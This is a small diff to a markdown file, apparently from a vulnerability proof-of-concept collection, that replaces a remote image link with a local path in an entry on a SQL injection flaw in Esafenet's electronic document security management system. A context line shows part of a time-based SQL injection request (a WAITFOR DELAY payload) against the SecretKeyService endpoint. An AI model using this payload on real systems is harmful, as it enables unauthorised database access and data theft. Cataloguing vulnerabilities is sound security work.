@@ -15,4 +15,4 @@ GET /CDGServer3/SecretKeyService?command=sameKeyName&keyName=1'+WAITFOR+DELAY+'0
 Host: your-ip
 ```
 
-![亿赛通电子文档安全管理系统 SecretKeyService SQL注入漏洞](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202408122206511.png)
+![亿赛通电子文档安全管理系统 SecretKeyService SQL注入漏洞](images/hboxk202408122206511.png)
